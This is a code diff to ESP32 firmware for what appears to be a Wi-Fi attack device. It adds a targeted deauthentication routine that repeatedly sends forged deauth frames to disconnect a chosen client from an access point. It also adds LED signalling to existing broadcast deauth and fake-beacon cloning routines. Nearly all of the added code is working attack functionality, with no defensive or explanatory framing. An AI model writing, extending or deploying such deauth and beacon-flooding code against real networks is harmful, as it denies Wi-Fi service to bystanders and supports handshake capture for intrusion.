@@ -11,6 +11,7 @@
 
 #include "attack_method.h"
 #include "attack.h"
+#include "attack_method.h"
 #include "attack_dos.h"
 #include "esp_wifi.h"
 #include "hydra_ssd1306_display.h"
@@ -42,6 +43,49 @@ static void timer_send_deauth_frame(void *arg) {
     }
 
     wsl_bypasser_send_deauth_frame(ap);
+    attack_led_packet_pulse();
+}
+
+/* ── unicast deauth against a single client ─────────────────────────────── */
+static esp_timer_handle_t station_deauth_timer = NULL;
+static uint8_t station_deauth_bssid[6];
+static uint8_t station_deauth_client[6];
+
+static void timer_send_station_deauth(void *arg)
+{
+    (void) arg;
+    wsl_bypasser_send_deauth_targeted(station_deauth_bssid, station_deauth_client);
+    attack_led_packet_pulse();
+}
+
+void attack_method_deauth_station_start(const uint8_t *bssid, const uint8_t *client)
+{
+    memcpy(station_deauth_bssid, bssid, 6);
+    memcpy(station_deauth_client, client, 6);
+
+    attack_method_deauth_station_stop();
+
+    esp_wifi_set_ps(WIFI_PS_NONE);
+
+    const esp_timer_create_args_t timer_args = {
+        .callback = &timer_send_station_deauth,
+        .name = "station_deauth"
+    };
+    ESP_ERROR_CHECK(esp_timer_create(&timer_args, &station_deauth_timer));
+    ESP_ERROR_CHECK(esp_timer_start_periodic(station_deauth_timer, 100000));
+
+    ESP_LOGI(TAG, "Deauth aimed at %02x:%02x:%02x:%02x:%02x:%02x via %02x:%02x:%02x:%02x:%02x:%02x",
+             client[0], client[1], client[2], client[3], client[4], client[5],
+             bssid[0], bssid[1], bssid[2], bssid[3], bssid[4], bssid[5]);
+}
+
+void attack_method_deauth_station_stop(void)
+{
+    if (station_deauth_timer != NULL) {
+        esp_timer_stop(station_deauth_timer);
+        esp_timer_delete(station_deauth_timer);
+        station_deauth_timer = NULL;
+    }
 }
 
 static esp_timer_handle_t deauth_timer_handles[MAX_ATTACK_TARGETS];
@@ -129,6 +173,7 @@ static void super_clone_task(void *pvParameters) {
             uint8_t ssid_len = strlen(fake_ssid);
 
             wsl_bypasser_send_beacon_frame(clone_mac_pool[i], (uint8_t *)fake_ssid, ssid_len, target_channel);
+            attack_led_packet_pulse();
         }
         vTaskDelay(pdMS_TO_TICKS(100));
     }
